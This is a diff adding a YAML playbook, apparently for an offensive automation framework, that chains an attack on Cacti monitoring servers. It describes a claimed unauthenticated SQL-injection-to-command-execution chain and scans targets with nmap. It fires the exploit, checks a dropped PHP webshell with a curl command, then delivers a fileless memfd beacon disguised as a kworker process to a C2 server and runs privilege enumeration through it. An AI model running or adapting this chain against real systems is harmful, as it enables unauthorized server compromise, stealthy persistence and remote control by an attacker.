@@ -1,0 +1,117 @@
+name: apt_cacti_http2shell
+version: 1
+description: 'Cacti monitoring server compromise with the 4http2shell zero day:
+  four unauthenticated HTTP requests (auth_profile.php guest session, the
+  unvalidated preview_graphs_per_page settings write, graph_view.php
+  concatenating that stored value into the SQL LIMIT clause so PDO
+  executes the stacked UPDATE of poller_item.arg1, graph_realtime.php
+  popping the stored command) leave a PHP command shell in the Cacti
+  webroot, from which the Linux fileless beacon deploys (memfd_create +
+  execve, kworker camo). Poller runs as the Cacti web user on normal
+  deployments (www-data/apache) and as root in the published lab.
+  Windows targets use apt_compressloader_beacon instead. The C2 must be
+  running (c2_server start).
+
+  Usage: apt_chain apt_cacti_http2shell'
+enabled: true
+tags:
+- apt
+- linux
+- cacti
+- webshell
+- 0day
+- c2
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+  c2_port: '4444'
+  web_port: '80'
+  cacti_path: /cacti
+  client: blacksandbeacon
+  client_target: ''
+  bofs_run: whoami_linux,is_sudo,suid_enum
+  bof_wait: '20'
+  beacon_wait: '45'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the engagement target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: 'Quiet TCP-connect scan once (no sudo, no rescan): produces the nmap XML contract.'
+  run: nmap -Pn -sT -sV --open -p 21,22,25,80,111,445,139,1433,2121,2375,2376,3306,3389,5432,5900,5985,6000,8009,8080
+    -oA sessions/scan_{target}.nmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: fingerprint
+  phase: enum
+  description: Confirm Cacti answers on the web port before spending the exploit.
+  run: curl -sI http://{target}:{web_port}{cacti_path}/auth_profile.php
+  capture: cacti_http_code
+  capture_regex: 'HTTP/[0-9.]+ (?P<cacti_http_code>[0-9]{3})'
+  timeout: 60
+- id: exploit
+  phase: exploit
+  description: Run the four-request 4http2shell chain (guest session, settings write, stacked UPDATE, realtime poller).
+  run: python3 modules/atomic_exploit_bridge.py run --id cacti_4http2shell --rhost {target}
+    --port {web_port} --feed
+  timeout: 300
+  continue_on_error: false
+  sinks:
+  - world_model
+  - killchain
+  - intel_graph
+  - attack_graph
+  - c2_surfaces
+  - objectives
+  - report
+- id: verify_webshell
+  phase: postexp
+  description: Query the dropped PHP shell directly (id proof).
+  run: curl -s http://{target}:{web_port}{cacti_path}/4http-shell.php?c=id
+  timeout: 60
+  continue_on_error: true
+- id: c2_ready
+  phase: c2
+  description: Ensure the headless C2 (stage endpoint + beacon channel) is up.
+  run: c2_server start --port {c2_port}
+  timeout: 120
+  continue_on_error: true
+- id: beacon_build
+  phase: c2
+  description: Build the beacon ELF and stage it with its config on the C2 paths.
+  run: blacksandbeacon
+  timeout: 900
+  continue_on_error: false
+- id: deliver_beacon
+  phase: c2
+  description: Deploy the beacon through the webshell command channel (memfd fileless stager fallback chain).
+  run: bof_deploy {client} {target} --wait {beacon_wait}
+  capture: beacon_checkin
+  capture_regex: 'checked in: (?P<beacon_client_id>[A-Za-z0-9_-]+)'
+  timeout: 240
+- id: bof_sweep
+  phase: c2
+  description: Run the BOF train over the live beacon and collect in-beacon outputs.
+  run: bof_train {beacon_client_id} --bofs {bofs_run} --wait {bof_wait}
+  when: beacon_client_id
+  timeout: 300
+- id: verify_beacons
+  phase: postexp
+  description: List every beacon the C2 has seen for this run.
+  run: bof_beacons
+  timeout: 60
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
